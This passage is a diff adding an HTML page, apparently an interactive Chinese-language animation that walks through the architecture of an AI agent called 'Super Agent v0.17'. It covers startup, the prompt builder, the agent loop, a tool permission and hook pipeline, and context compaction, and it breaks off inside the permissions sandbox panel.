@@ -1,0 +1,2082 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Super Agent v0.17 全项目流程交互动画与源码对照 — 17-sa-permissions</title>
+  <script src="https://www.gstatic.com/antigravity/web/dev/tailwindcss.min.js"></script>
+  <style>
+    /* Standalone theme tokens for direct browser viewing */
+    :root {
+      --background: #f8fafc;
+      --content: #f1f5f9;
+      --card: #ffffff;
+      --sidebar: #e2e8f0;
+      --border: #cbd5e1;
+      --card-border: #e2e8f0;
+      --foreground: #0f172a;
+      --muted-foreground: #475569;
+      --code-foreground: #1e293b;
+      --primary: #2563eb;
+      --primary-foreground: #ffffff;
+      --secondary: #e2e8f0;
+      --secondary-foreground: #1e293b;
+      --success: #16a34a;
+      --warning: #d97706;
+      --error: #dc2626;
+      --chart-1: #2563eb;
+      --chart-2: #0891b2;
+      --chart-3: #7c3aed;
+      --chart-4: #4f46e5;
+    }
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --background: #0b1120;
+        --content: #111827;
+        --card: #1e293b;
+        --sidebar: #0f172a;
+        --border: #334155;
+        --card-border: #273449;
+        --foreground: #f1f5f9;
+        --muted-foreground: #94a3b8;
+        --code-foreground: #e2e8f0;
+        --primary: #3b82f6;
+        --primary-foreground: #ffffff;
+        --secondary: #334155;
+        --secondary-foreground: #f1f5f9;
+        --success: #22c55e;
+        --warning: #f59e0b;
+        --error: #ef4444;
+        --chart-1: #60a5fa;
+        --chart-2: #22d3ee;
+        --chart-3: #a78bfa;
+        --chart-4: #818cf8;
+      }
+    }
+    body {
+      font-family: system-ui, -apple-system, "Segoe UI", "PingFang SC", "Microsoft YaHei", sans-serif;
+      font-size: 14px;
+    }
+
+    * { box-sizing: border-box; }
+
+    /* Smooth SVG edge flow animation */
+    @keyframes dashFlow {
+      to { stroke-dashoffset: -28; }
+    }
+    @keyframes pulseRing {
+      0%, 100% { opacity: 0.35; stroke-width: 2; }
+      50% { opacity: 0.9; stroke-width: 4; }
+    }
+    @keyframes fadeSlideIn {
+      from { opacity: 0; transform: translateY(4px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .edge-base {
+      fill: none;
+      stroke: var(--border);
+      stroke-width: 1.75;
+      transition: stroke 0.25s ease, stroke-width 0.25s ease, opacity 0.25s ease;
+    }
+    .edge-active {
+      stroke: var(--primary);
+      stroke-width: 2.75;
+      stroke-dasharray: 8 6;
+      animation: dashFlow 0.85s linear infinite;
+    }
+    .edge-active-warn {
+      stroke: var(--warning);
+      stroke-width: 2.75;
+      stroke-dasharray: 8 6;
+      animation: dashFlow 0.85s linear infinite;
+    }
+    .edge-active-danger {
+      stroke: var(--error);
+      stroke-width: 2.75;
+      stroke-dasharray: 8 6;
+      animation: dashFlow 0.85s linear infinite;
+    }
+    .edge-active-success {
+      stroke: var(--success);
+      stroke-width: 2.75;
+      stroke-dasharray: 8 6;
+      animation: dashFlow 0.85s linear infinite;
+    }
+
+    .node-group {
+      cursor: pointer;
+    }
+    .node-rect {
+      fill: var(--card);
+      stroke: var(--border);
+      stroke-width: 1.5;
+      transition: fill 0.25s ease, stroke 0.25s ease, stroke-width 0.25s ease;
+    }
+    .node-group:hover .node-rect {
+      stroke: var(--primary);
+      stroke-width: 2;
+    }
+    .node-active .node-rect {
+      stroke: var(--primary);
+      stroke-width: 2.5;
+      fill: color-mix(in srgb, var(--primary) 12%, var(--card));
+    }
+    .node-done .node-rect {
+      stroke: var(--success);
+      stroke-width: 1.75;
+      fill: color-mix(in srgb, var(--success) 7%, var(--card));
+    }
+    .node-blocked .node-rect {
+      stroke: var(--error);
+      stroke-width: 2.5;
+      fill: color-mix(in srgb, var(--error) 12%, var(--card));
+    }
+    .node-warn .node-rect {
+      stroke: var(--warning);
+      stroke-width: 2.5;
+      fill: color-mix(in srgb, var(--warning) 12%, var(--card));
+    }
+    .node-pulse {
+      fill: none;
+      stroke: var(--primary);
+      opacity: 0;
+      pointer-events: none;
+    }
+    .node-active .node-pulse {
+      animation: pulseRing 1.5s ease-in-out infinite;
+    }
+    .node-blocked .node-pulse {
+      stroke: var(--error);
+      animation: pulseRing 1.2s ease-in-out infinite;
+    }
+    .node-warn .node-pulse {
+      stroke: var(--warning);
+      animation: pulseRing 1.4s ease-in-out infinite;
+    }
+
+    .zone-box {
+      fill: color-mix(in srgb, var(--content) 65%, transparent);
+      stroke: var(--border);
+      stroke-width: 1.25;
+      stroke-dasharray: 5 4;
+    }
+    .zone-highlight {
+      fill: color-mix(in srgb, var(--primary) 7%, var(--content));
+      stroke: color-mix(in srgb, var(--primary) 55%, var(--border));
+    }
+
+    .code-line {
+      display: grid;
+      grid-template-columns: 3.2rem 1fr;
+      gap: 0.75rem;
+      padding: 1px 10px;
+      border-left: 3px solid transparent;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      font-size: 12px;
+      line-height: 1.6;
+      white-space: pre;
+    }
+    .code-line.hl {
+      background: color-mix(in srgb, var(--primary) 14%, transparent);
+      border-left-color: var(--primary);
+    }
+    .code-line.hl-warn {
+      background: color-mix(in srgb, var(--warning) 16%, transparent);
+      border-left-color: var(--warning);
+    }
+    .code-line.hl-danger {
+      background: color-mix(in srgb, var(--error) 16%, transparent);
+      border-left-color: var(--error);
+    }
+    .code-line.hl-success {
+      background: color-mix(in srgb, var(--success) 14%, transparent);
+      border-left-color: var(--success);
+    }
+    .code-num {
+      color: var(--muted-foreground);
+      text-align: right;
+      user-select: none;
+      opacity: 0.75;
+    }
+
+    /* Syntax tokens adapted to light/dark semantic variables */
+    .tok-kw { color: var(--chart-3); font-weight: 600; }
+    .tok-str { color: var(--success); }
+    .tok-cmt { color: var(--muted-foreground); font-style: italic; }
+    .tok-fn { color: var(--primary); }
+    .tok-num { color: var(--warning); }
+    .tok-type { color: var(--chart-2); }
+
+    .step-fade {
+      animation: fadeSlideIn 0.22s ease-out;
+    }
+
+    .no-scrollbar::-webkit-scrollbar { height: 6px; width: 6px; }
+    .no-scrollbar::-webkit-scrollbar-thumb {
+      background: var(--border);
+      border-radius: 999px;
+    }
+  </style>
+</head>
+<body class="bg-[var(--background)] text-[var(--foreground)] antialiased m-0 p-0">
+  <div class="max-w-[1480px] mx-auto p-3 sm:p-5 space-y-4">
+
+    <!-- Header & Playback Controls -->
+    <header class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 space-y-3">
+      <div class="flex flex-wrap items-start justify-between gap-3">
+        <div class="space-y-1 min-w-0">
+          <div class="flex flex-wrap items-center gap-2">
+            <h1 class="text-lg sm:text-xl font-bold tracking-tight m-0">
+              Super Agent v0.17 全项目流程交互动画
+            </h1>
+            <span class="text-xs font-mono px-2 py-0.5 rounded-full bg-[var(--secondary)] text-[var(--secondary-foreground)] border border-[var(--border)]">
+              17-sa-permissions
+            </span>
+            <span id="phaseBadge" class="text-xs font-semibold px-2.5 py-0.5 rounded-full bg-[var(--primary)] text-[var(--primary-foreground)]">
+              Step 1 / 8
+            </span>
+          </div>
+          <p class="text-xs text-[var(--muted-foreground)] m-0">
+            从 <code class="font-mono text-[var(--code-foreground)]">src/index.ts</code> 启动装配到 <code class="font-mono text-[var(--code-foreground)]">agentLoop</code> 推理、权限与 Hook 管线、Prompt Cache 核算及四级上下文压缩的完整源码对照
+          </p>
+        </div>
+
+        <!-- Playback Buttons -->
+        <div class="flex flex-wrap items-center gap-2">
+          <button id="btnPlay" class="px-3 py-1.5 rounded-lg text-xs font-semibold bg-[var(--primary)] text-[var(--primary-foreground)] hover:opacity-90 transition cursor-pointer">
+            ▶ 自动播放
+          </button>
+          <button id="btnPrev" class="px-2.5 py-1.5 rounded-lg text-xs font-medium bg-[var(--secondary)] text-[var(--secondary-foreground)] border border-[var(--border)] hover:opacity-85 transition cursor-pointer">
+            ← 上一步
+          </button>
+          <button id="btnNext" class="px-2.5 py-1.5 rounded-lg text-xs font-medium bg-[var(--secondary)] text-[var(--secondary-foreground)] border border-[var(--border)] hover:opacity-85 transition cursor-pointer">
+            下一步 →
+          </button>
+          <button id="btnReset" class="px-2.5 py-1.5 rounded-lg text-xs font-medium bg-[var(--content)] text-[var(--foreground)] border border-[var(--border)] hover:opacity-85 transition cursor-pointer">
+            ↺ 重置
+          </button>
+          <select id="speedSelect" aria-label="播放速度" class="px-2 py-1.5 rounded-lg text-xs bg-[var(--content)] text-[var(--foreground)] border border-[var(--border)] cursor-pointer">
+            <option value="4200">0.75x 慢速</option>
+            <option value="2800" selected>1.0x 标准</option>
+            <option value="1600">1.5x 快速</option>
+          </select>
+        </div>
+      </div>
+
+      <!-- Scenario Presets -->
+      <div class="flex flex-wrap items-center gap-2 pt-2 border-t border-[var(--card-border)]">
+        <span class="text-xs font-semibold text-[var(--muted-foreground)] mr-1">运行场景：</span>
+        <div id="scenarioBar" class="flex flex-wrap gap-1.5"></div>
+      </div>
+
+      <!-- 8-Stage Timeline Strip -->
+      <div id="timelineBar" class="flex items-center gap-1.5 overflow-x-auto whitespace-nowrap pb-1 no-scrollbar"></div>
+    </header>
+
+    <!-- Main Workspace: Left Architecture Canvas + Right Code & Inspector -->
+    <div class="grid grid-cols-1 xl:grid-cols-12 gap-4 items-start">
+
+      <!-- Left: Interactive Animated Architecture SVG -->
+      <section class="xl:col-span-7 bg-[var(--card)] border border-[var(--border)] rounded-xl p-3 sm:p-4 space-y-3 min-w-0">
+        <div class="flex flex-wrap items-center justify-between gap-2">
+          <div>
+            <h2 class="text-sm font-bold m-0 flex items-center gap-2">
+              <span class="inline-block w-2.5 h-2.5 rounded-full bg-[var(--primary)]"></span>
+              全项目动态数据流架构图
+            </h2>
+            <p class="text-xs text-[var(--muted-foreground)] m-0 mt-0.5">
+              点击任意模块节点可直达对应阶段与真实源码；观察高亮链路与流动数据包
+            </p>
+          </div>
+          <div class="flex flex-wrap items-center gap-3 text-xs text-[var(--muted-foreground)]">
+            <span class="flex items-center gap-1"><span class="w-2.5 h-2.5 rounded-sm bg-[var(--primary)] inline-block"></span>执行中</span>
+            <span class="flex items-center gap-1"><span class="w-2.5 h-2.5 rounded-sm bg-[var(--success)] inline-block"></span>已完成</span>
+            <span class="flex items-center gap-1"><span class="w-2.5 h-2.5 rounded-sm bg-[var(--warning)] inline-block"></span>告警/改写</span>
+            <span class="flex items-center gap-1"><span class="w-2.5 h-2.5 rounded-sm bg-[var(--error)] inline-block"></span>拦截/熔断</span>
+          </div>
+        </div>
+
+        <!-- SVG Canvas -->
+        <div class="w-full overflow-x-auto rounded-lg border border-[var(--card-border)] bg-[var(--content)] p-1">
+          <svg id="archSvg" viewBox="0 0 920 595" class="w-full min-w-[740px] h-auto block select-none" role="img" aria-label="Super Agent v0.17 架构流程图">
+            <defs>
+              <marker id="arrow-muted" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1.5 L 9 5 L 0 8.5 z" fill="var(--border)" />
+              </marker>
+              <marker id="arrow-primary" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1.5 L 9 5 L 0 8.5 z" fill="var(--primary)" />
+              </marker>
+              <marker id="arrow-warn" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1.5 L 9 5 L 0 8.5 z" fill="var(--warning)" />
+              </marker>
+              <marker id="arrow-danger" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1.5 L 9 5 L 0 8.5 z" fill="var(--error)" />
+              </marker>
+              <marker id="arrow-success" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse">
+                <path d="M 0 1.5 L 9 5 L 0 8.5 z" fill="var(--success)" />
+              </marker>
+            </defs>
+
+            <!-- Background Architectural Zones -->
+            <rect id="zone-boot" class="zone-box" x="14" y="14" width="218" height="252" rx="12" />
+            <text x="26" y="34" font-size="12" font-weight="700" fill="var(--muted-foreground)">① 子系统装配与外部能力</text>
+
+            <rect id="zone-input" class="zone-box" x="248" y="14" width="658" height="106" rx="12" />
+            <text x="260" y="34" font-size="12" font-weight="700" fill="var(--muted-foreground)">② CLI 交互入口 · 命令分发 · Prompt 管道</text>
+
+            <rect id="zone-loop" class="zone-box" x="248" y="136" width="382" height="304" rx="12" />
+            <text x="260" y="156" font-size="12" font-weight="700" fill="var(--muted-foreground)">④⑤ Agent 主循环 (agentLoop · MAX_STEPS=30)</text>
+
+            <rect id="zone-security" class="zone-box" x="646" y="136" width="260" height="304" rx="12" />
+            <text x="658" y="156" font-size="12" font-weight="700" fill="var(--primary)">⑥ v0.17 工具安全执行管线</text>
+
+            <rect id="zone-post" class="zone-box" x="14" y="456" width="892" height="124" rx="12" />
+            <text x="26" y="476" font-size="12" font-weight="700" fill="var(--muted-foreground)">⑦⑧ 步后记账 · 会话落盘 · 回合后四级上下文治理</text>
+
+            <!-- Edges Layer -->
+            <g id="edgesLayer">
+              <!-- Boot to CLI & Registry -->
+              <path id="edge-boot-cli" class="edge-base" d="M 218 76 L 266 76" marker-end="url(#arrow-muted)" />
+              <path id="edge-boot-prompt" class="edge-base" d="M 218 190 C 234 190, 232 104, 678 104 L 678 96" marker-end="url(#arrow-muted)" />
+              <path id="edge-boot-sec" class="edge-base" d="M 122 266 L 122 332 L 264 332" marker-end="url(#arrow-muted)" />
+
+              <!-- CLI -> Dispatcher -> PromptBuilder -->
+              <path id="edge-cli-cmd" class="edge-base" d="M 412 76 L 456 76" marker-end="url(#arrow-muted)" />
+              <path id="edge-cmd-prompt" class="edge-base" d="M 632 76 L 676 76" marker-end="url(#arrow-muted)" />
+
+              <!-- PromptBuilder -> PreDefense -->
+              <path id="edge-prompt-defense" class="edge-base" d="M 780 106 L 780 124 L 352 124 L 352 172" marker-end="url(#arrow-muted)" />
+
+              <!-- PreDefense -> RoleFilter -> StreamLLM -->
+              <path id="edge-defense-role" class="edge-base" d="M 434 202 L 462 202" marker-end="url(#arrow-muted)" />
+              <path id="edge-role-llm" class="edge-base" d="M 540 234 L 540 264 L 434 264 L 434 274" marker-end="url(#arrow-muted)" />
+
+              <!-- StreamLLM <-> LoopDetect -->
+              <path id="edge-llm-loop" class="edge-base" d="M 434 334 L 434 366" marker-end="url(#arrow-muted)" />
+              <path id="edge-loop-next" class="edge-base" d="M 332 396 L 278 396 L 278 202 L 266 202" marker-end="url(#arrow-muted)" />
+
+              <!-- StreamLLM -> Security Pipeline -->
+              <path id="edge-llm-sec" class="edge-base" d="M 612 304 L 664 304 L 664 202 L 668 202" marker-end="url(#arrow-muted)" />
+
+              <!-- Inside Security Pipeline (vertical chain) -->
+              <path id="edge-sec-1-2" class="edge-base" d="M 776 226 L 776 244" marker-end="url(#arrow-muted)" />
+              <path id="edge-sec-2-3" class="edge-base" d="M 776 290 L 776 308" marker-end="url(#arrow-muted)" />
+              <path id="edge-sec-3-4" class="edge-base" d="M 776 354 L 776 372" marker-end="url(#arrow-muted)" />
+
+              <!-- Security Pipeline back to Loop / Usage -->
+              <path id="edge-sec-back" class="edge-base" d="M 668 398 L 570 398" marker-end="url(#arrow-muted)" />
+
+              <!-- Loop -> Usage & Budget -->
+              <path id="edge-loop-usage" class="edge-base" d="M 434 426 L 434 494" marker-end="url(#arrow-muted)" />
+
+              <!-- Usage -> SessionStore -> PostTurn Funnel -->
+              <path id="edge-usage-session" class="edge-base" d="M 294 528 L 244 528" marker-end="url(#arrow-muted)" />
+              <path id="edge-usage-funnel" class="edge-base" d="M 574 528 L 614 528" marker-end="url(#arrow-muted)" />
+
+              <!-- PostTurn Funnel back to CLI ask() -->
+              <path id="edge-funnel-cli" class="edge-base" d="M 888 494 L 888 124 L 338 124 L 338 106" marker-end="url(#arrow-muted)" />
+            </g>
+
+            <!-- Nodes Layer -->
+            <g id="nodesLayer">
+              <!-- Zone 1: Boot & Subsystems (Stage 0) -->
+              <g class="node-group" data-node="boot-registry" data-stage="0">
+                <rect class="node-pulse" x="26" y="46" width="192" height="58" rx="9" />
+                <rect class="node-rect" x="26" y="46" width="192" height="58" rx="9" />
+                <text x="38" y="68" font-size="13" font-weight="700" fill="var(--foreground)">ToolRegistry + MCP</text>
+                <text x="38" y="88" font-size="12" fill="var(--muted-foreground)">10内置 + tool_search + MCP</text>
+              </g>
+
+              <g class="node-group" data-node="boot-knowledge" data-stage="0">
+                <rect class="node-pulse" x="26" y="116" width="192" height="62" rx="9" />
+                <rect class="node-rect" x="26" y="116" width="192" height="62" rx="9" />
+                <text x="38" y="138" font-size="13" font-weight="700" fill="var(--foreground)">Memory / RAG / Skills</text>
+                <text x="38" y="158" font-size="12" fill="var(--muted-foreground)">.memory · SQLite+vec · .skills</text>
+              </g>
+
+              <g class="node-group" data-node="boot-plugins" data-stage="0">
+                <rect class="node-pulse" x="26" y="190" width="192" height="62" rx="9" />
+                <rect class="node-rect" x="26" y="190" width="192" height="62" rx="9" />
+                <text x="38" y="212" font-size="13" font-weight="700" fill="var(--foreground)">Plugins &amp; HookPipeline</text>
+                <text x="38" y="232" font-size="12" fill="var(--muted-foreground)">supabase · pre/post hooks</text>
+              </g>
+
+              <!-- Memory/State side card -->
+              <g class="node-group" data-node="state-store" data-stage="2">
+                <rect class="node-pulse" x="14" y="284" width="218" height="156" rx="11" />
+                <rect class="node-rect" x="14" y="284" width="218" height="156" rx="11" />
+                <text x="26" y="308" font-size="13" font-weight="700" fill="var(--foreground)">运行时共享状态</text>
+                <text x="26" y="330" font-size="12" fill="var(--muted-foreground)">• messages[] 对话历史</text>
+                <text x="26" y="350" font-size="12" fill="var(--muted-foreground)">• timestamps Map&lt;idx, ms&gt;</text>
+                <text x="26" y="370" font-size="12" fill="var(--muted-foreground)">• TokenTracker &amp; Budget</text>
+                <text x="26" y="390" font-size="12" fill="var(--muted-foreground)">• activeSkills &amp; Role</text>
+                <text id="svgRolePill" x="26" y="422" font-size="12" font-weight="700" fill="var(--primary)">当前角色: owner</text>
+              </g>
+
+              <!-- Zone 2: Input & Prompt (Stages 1 & 2) -->
+              <g class="node-group" data-node="cli-ask" data-stage="1">
+                <rect class="node-pulse" x="266" y="46" width="146" height="60" rx="9" />
+                <rect class="node-rect" x="266" y="46" width="146" height="60" rx="9" />
+                <text x="278" y="69" font-size="13" font-weight="700" fill="var(--foreground)">readline ask()</text>
+                <text x="278" y="89" font-size="12" fill="var(--muted-foreground)">接收输入 / exit 退出</text>
+              </g>
+
+              <g class="node-group" data-node="cmd-dispatch" data-stage="1">
+                <rect class="node-pulse" x="456" y="46" width="176" height="60" rx="9" />
+                <rect class="node-rect" x="456" y="46" width="176" height="60" rx="9" />
+                <text x="468" y="69" font-size="13" font-weight="700" fill="var(--foreground)">CommandDispatcher</text>
+                <text x="468" y="89" font-size="12" fill="var(--muted-foreground)">/role /hooks /plugin /skill</text>
+              </g>
+
+              <g class="node-group" data-node="prompt-builder" data-stage="2">
+                <rect class="node-pulse" x="676" y="46" width="214" height="60" rx="9" />
+                <rect class="node-rect" x="676" y="46" width="214" height="60" rx="9" />
+                <text x="688" y="69" font-size="13" font-weight="700" fill="var(--foreground)">PromptBuilder (7 Pipes)</text>
+                <text x="688" y="89" font-size="12" fill="var(--muted-foreground)">规则·工具·记忆·RAG·Skill</text>
+              </g>
+
+              <!-- Zone 3: Agent Loop (Stages 3 & 4) -->
+              <g class="node-group" data-node="pre-defense" data-stage="3">
+                <rect class="node-pulse" x="266" y="172" width="168" height="62" rx="9" />
+                <rect class="node-rect" x="266" y="172" width="168" height="62" rx="9" />
+                <text x="278" y="195" font-size="13" font-weight="700" fill="var(--foreground)">步前即时防线</text>
+                <text x="278" y="215" font-size="12" fill="var(--muted-foreground)">截断 + TTL (0 LLM 成本)</text>
+              </g>
+
+              <g class="node-group" data-node="role-filter" data-stage="3">
+                <rect class="node-pulse" x="462" y="172" width="154" height="62" rx="9" />
+                <rect class="node-rect" x="462" y="172" width="154" height="62" rx="9" />
+                <text x="474" y="195" font-size="13" font-weight="700" fill="var(--foreground)">三道权限过滤</text>
+                <text x="474" y="215" font-size="12" fill="var(--muted-foreground)">Profile·Defer·Role</text>
+              </g>
+
+              <g class="node-group" data-node="stream-llm" data-stage="4">
+                <rect class="node-pulse" x="266" y="274" width="346" height="60" rx="9" />
+                <rect class="node-rect" x="266" y="274" width="346" height="60" rx="9" />
+                <text x="280" y="297" font-size="13" font-weight="700" fill="var(--foreground)">streamText() + 步骤级指数退避重试</text>
+                <text x="280" y="317" font-size="12" fill="var(--muted-foreground)">AI SDK v7 流式消费 · retry.ts (MAX=3 · 429/5xx)</text>
+              </g>
+
+              <g class="node-group" data-node="loop-detect" data-stage="4">
+                <rect class="node-pulse" x="332" y="366" width="238" height="60" rx="9" />
+                <rect class="node-rect" x="332" y="366" width="238" height="60" rx="9" />
+                <text x="346" y="389" font-size="13" font-weight="700" fill="var(--foreground)">死循环检测 (loop-detection)</text>
+                <text x="346" y="409" font-size="12" fill="var(--muted-foreground)">SHA256 指纹 · 重复 / 乒乓 / 熔断</text>
+              </g>
+
+              <!-- Zone 4: Tool Security Pipeline (Stage 5) -->
+              <g class="node-group" data-node="sec-bash" data-stage="5">
+                <rect class="node-pulse" x="668" y="172" width="218" height="54" rx="9" />
+                <rect class="node-rect" x="668" y="172" width="218" height="54" rx="9" />
+                <text x="680" y="194" font-size="13" font-weight="700" fill="var(--foreground)">1. Bash 风险分类器</text>
+                <text x="680" y="213" font-size="12" fill="var(--muted-foreground)">dangerous 拦截 / moderate 告警</text>
+              </g>
+
+              <g class="node-group" data-node="sec-prehook" data-stage="5">
+                <rect class="node-pulse" x="668" y="244" width="218" height="46" rx="9" />
+                <rect class="node-rect" x="668" y="244" width="218" height="46" rx="9" />
+                <text x="680" y="264" font-size="13" font-weight="700" fill="var(--foreground)">2. Pre-Tool Hooks</text>
+                <text x="680" y="281" font-size="12" fill="var(--muted-foreground)">audit-log · allow / modify / block</text>
+              </g>
+
+              <g class="node-group" data-node="sec-exec" data-stage="5">
+                <rect class="node-pulse" x="668" y="308" width="218" height="46" rx="9" />
+                <rect class="node-rect" x="668" y="308" width="218" height="46" rx="9" />
+                <text x="680" y="328" font-size="13" font-weight="700" fill="var(--foreground)">3. 读写锁 + Execute + 截断</text>
+                <text x="680" y="345" font-size="12" fill="var(--muted-foreground)">共享并发 / 独占串行 · 60/40 截断</text>
+              </g>
+
+              <g class="node-group" data-node="sec-posthook" data-stage="5">
+                <rect class="node-pulse" x="668" y="372" width="218" height="54" rx="9" />
+                <rect class="node-rect" x="668" y="372" width="218" height="54" rx="9" />
+                <text x="680" y="394" font-size="13" font-weight="700" fill="var(--foreground)">4. Post-Hooks + 释放锁</text>
+                <text x="680" y="413" font-size="12" fill="var(--muted-foreground)">bash-timestamp · drainQueue()</text>
+              </g>
+
+              <!-- Zone 5: Post-Step & Post-Turn (Stages 6 & 7) -->
+              <g class="node-group" data-node="session-store" data-stage="7">
+                <rect class="node-pulse" x="28" y="494" width="216" height="70" rx="9" />
+                <rect class="node-rect" x="28" y="494" width="216" height="70" rx="9" />
+                <text x="40" y="518" font-size="13" font-weight="700" fill="var(--foreground)">SessionStore 落盘</text>
+                <text x="40" y="538" font-size="12" fill="var(--muted-foreground)">finally → appendAll()</text>
+                <text x="40" y="555" font-size="12" fill="var(--muted-foreground)">.sessions/default.jsonl</text>
+              </g>
+
+              <g class="node-group" data-node="usage-tracker" data-stage="6">
+                <rect class="node-pulse" x="294" y="494" width="280" height="70" rx="9" />
+                <rect class="node-rect" x="294" y="494" width="280" height="70" rx="9" />
+                <text x="308" y="518" font-size="13" font-weight="700" fill="var(--foreground)">步后记账 &amp; Prompt Cache</text>
+                <text x="308" y="538" font-size="12" fill="var(--muted-foreground)">normalizeUsage · PRICE_TABLE</text>
+                <text x="308" y="555" font-size="12" fill="var(--muted-foreground)">budget (320K) · .usage/today.jsonl</text>
+              </g>
+
+              <g class="node-group" data-node="post-funnel" data-stage="7">
+                <rect class="node-pulse" x="614" y="494" width="276" height="70" rx="9" />
+                <rect class="node-rect" x="614" y="494" width="276" height="70" rx="9" />
+                <text x="628" y="518" font-size="13" font-weight="700" fill="var(--foreground)">回合后四级上下文治理</text>
+                <text x="628" y="538" font-size="12" fill="var(--muted-foreground)">Defense → Microcompact → Summarize</text>
+                <text x="628" y="555" font-size="12" fill="var(--muted-foreground)">rebaseTimestamps + resetEstimate</text>
+              </g>
+            </g>
+
+            <!-- Dynamic Animated Data Packet Layer -->
+            <g id="packetLayer" style="pointer-events: none;">
+              <g id="packetGroup" opacity="0">
+                <rect id="packetBg" x="-52" y="-13" width="104" height="26" rx="13" fill="var(--primary)" />
+                <text id="packetLabel" x="0" y="4" text-anchor="middle" font-size="12" font-weight="700" fill="var(--primary-foreground)">data</text>
+              </g>
+            </g>
+          </svg>
+        </div>
+
+        <!-- Stage Narrative Summary Card -->
+        <div id="stageNarrative" class="rounded-lg border border-[var(--card-border)] bg-[var(--content)] p-3.5 space-y-2 step-fade">
+          <!-- Dynamically populated -->
+        </div>
+      </section>
+
+      <!-- Right: Source Code Viewer + Live State Inspector + Interactive Sandbox -->
+      <section class="xl:col-span-5 bg-[var(--card)] border border-[var(--border)] rounded-xl p-3 sm:p-4 space-y-3 min-w-0">
+        <!-- Panel Tabs -->
+        <div class="flex items-center gap-1.5 border-b border-[var(--card-border)] pb-2 overflow-x-auto whitespace-nowrap no-scrollbar">
+          <button data-tab="code" class="panel-tab px-3 py-1.5 rounded-lg text-xs font-semibold cursor-pointer transition">
+            📄 对应源码对照
+          </button>
+          <button data-tab="state" class="panel-tab px-3 py-1.5 rounded-lg text-xs font-semibold cursor-pointer transition">
+            📊 实时状态监视器
+          </button>
+          <button data-tab="sandbox" class="panel-tab px-3 py-1.5 rounded-lg text-xs font-semibold cursor-pointer transition">
+            🛡️ 权限与 Hook 沙盒
+          </button>
+        </div>
+
+        <!-- Tab 1: Code Viewer -->
+        <div id="tab-code" class="space-y-3">
+          <div id="codeFileTabs" class="flex flex-wrap items-center gap-1.5"></div>
+          <div class="rounded-lg border border-[var(--border)] bg-[var(--content)] overflow-hidden">
+            <div class="flex items-center justify-between px-3 py-2 border-b border-[var(--card-border)] bg-[var(--sidebar)]">
+              <span id="codeFilePath" class="text-xs font-mono font-semibold text-[var(--foreground)]"></span>
+              <span id="codeLineRange" class="text-xs font-mono text-[var(--muted-foreground)]"></span>
+            </div>
+            <div id="codeContainer" class="overflow-x-auto py-2 max-h-[430px] overflow-y-auto no-scrollbar"></div>
+          </div>
+          <div id="codeAnnotations" class="space-y-2"></div>
+        </div>
+
+        <!-- Tab 2: Live State Inspector -->
+        <div id="tab-state" class="hidden space-y-3">
+          <div class="grid grid-cols-2 gap-2.5">
+            <div class="p-2.5 rounded-lg border border-[var(--card-border)] bg-[var(--content)]">
+              <div class="text-xs text-[var(--muted-foreground)]">当前角色 / Profile</div>
+              <div id="stRole" class="text-sm font-bold font-mono mt-0.5 text-[var(--primary)]">owner / full</div>
+            </div>
+            <div class="p-2.5 rounded-lg border border-[var(--card-border)] bg-[var(--content)]">
+              <div class="text-xs text-[var(--muted-foreground)]">活跃工具 / 延迟工具</div>
+              <div id="stTools" class="text-sm font-bold font-mono mt-0.5">14 active · 3 deferred</div>
+            </div>
+          </div>
+
+          <div class="p-3 rounded-lg border border-[var(--card-border)] bg-[var(--content)] space-y-2">
+            <div class="flex items-center justify-between text-xs">
+              <span class="font-semibold">Token 预算 &amp; 上下文水位</span>
+              <span id="stBudgetText" class="font-mono text-[var(--muted-foreground)]">0 / 320,000 (0%)</span>
+            </div>
+            <div class="w-full h-2.5 rounded-full bg-[var(--sidebar)] overflow-hidden">
+              <div id="stBudgetBar" class="h-full rounded-full bg-[var(--primary)] transition-all duration-500" style="width: 4%"></div>
+            </div>
+            <div class="flex flex-wrap justify-between gap-2 text-xs text-[var(--muted-foreground)]">
+              <span id="stContextTokens">上下文估算: ~0 tokens</span>
+              <span id="stCacheHit">Prompt Cache 命中: --</span>
+            </div>
+          </div>
+
+          <div class="p-3 rounded-lg border border-[var(--card-border)] bg-[var(--content)] space-y-1.5">
+            <div class="text-xs font-semibold">PromptBuilder 7 条 Pipe 状态</div>
+            <div id="stPipes" class="flex flex-wrap gap-1.5"></div>
+          </div>
+
+          <div class="p-3 rounded-lg border border-[var(--card-border)] bg-[var(--content)] space-y-1.5">
+            <div class="text-xs font-semibold flex items-center justify-between">
+              <span>模拟终端日志流（还原真实 stdout）</span>
+              <span class="text-xs font-mono text-[var(--muted-foreground)]">pnpm start</span>
+            </div>
+            <pre id="stConsole" class="m-0 font-mono text-xs leading-relaxed text-[var(--code-foreground)] whitespace-pre-wrap max-h-[220px] overflow-y-auto no-scrollbar"></pre>
+          </div>
+        </div>
+
+        <!-- Tab 3: Interactive Permissions & Hooks Sandbox -->
+        <div id="tab-sandbox" class="hidden space-y-3">
+          <div class="p-3 rounded-lg border border-[var(--card-border)] bg-[var(--content)] space-y-3">
+            <div class="text-xs text-[var(--muted-foreground)]">
+              直接复用 <code class="font-mono">roles.ts</code>、<code class="font-mono">bash-classifier.ts</code> 与 <code class="font-mono">hook.ts</code> 真实规则，实时测试任意角色与命令在管线中的命运：
+            </div>
+
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-2.5">
+              <label class="space-y-1 block">
+                <span class="text-xs font-semibold">1. 选择当前角色 (/role)</span>
+                <select id="sbRole" class="w-full px-2.5 py-1.5 rounded-lg text-xs bg-[var(--card)] text-[var(--foreground)] border border-[var(--border)]">
